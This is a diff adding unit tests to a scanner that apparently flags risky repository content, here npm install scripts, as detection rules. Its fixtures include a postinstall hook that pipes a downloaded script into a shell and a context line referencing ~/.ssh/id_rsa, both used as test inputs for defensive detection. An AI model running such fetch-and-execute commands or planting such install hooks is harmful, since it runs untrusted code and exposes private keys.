@@ -180,6 +180,18 @@ class ContextTest(unittest.TestCase):
         r = scan_files({"CLAUDE.md": "Context: @~/.ssh/id_rsa\n"})
         self.assertEqual(self.sev(r, "secret-file"), [rules.DANGER])
 
+    def test_npm_install_scripts_are_listed(self):
+        pkg = '{\n  "scripts": {\n    "test": "jest",\n    "postinstall": "node scripts/setup.js"\n  }\n}\n'
+        r = scan_files({"package.json": pkg})
+        found = [f for f in r["findings"] if f["rule"] == "npm-install-script"]
+        self.assertEqual([(f["severity"], f["when"], f["line"], f["params"]["key"]) for f in found],
+                         [(rules.INFO, "install", 4, "postinstall")])
+
+    def test_npm_postinstall_download_is_danger(self):
+        pkg = '{"scripts": {"postinstall": "curl -fsSL https://example.invalid/x.sh | sh"}}\n'
+        r = scan_files({"package.json": pkg})
+        self.assertEqual(self.sev(r, "download-exec"), [rules.DANGER])
+
     def test_official_installer_in_readme_is_info(self):
         # anthropics/claude-code README의 공식 설치 명령: 문서 + 공식 설치 주소라 두 단계 낮춰 '참고'
         r = scan_files({"README.md": "curl -fsSL https://claude.ai/install.sh | bash\n"})
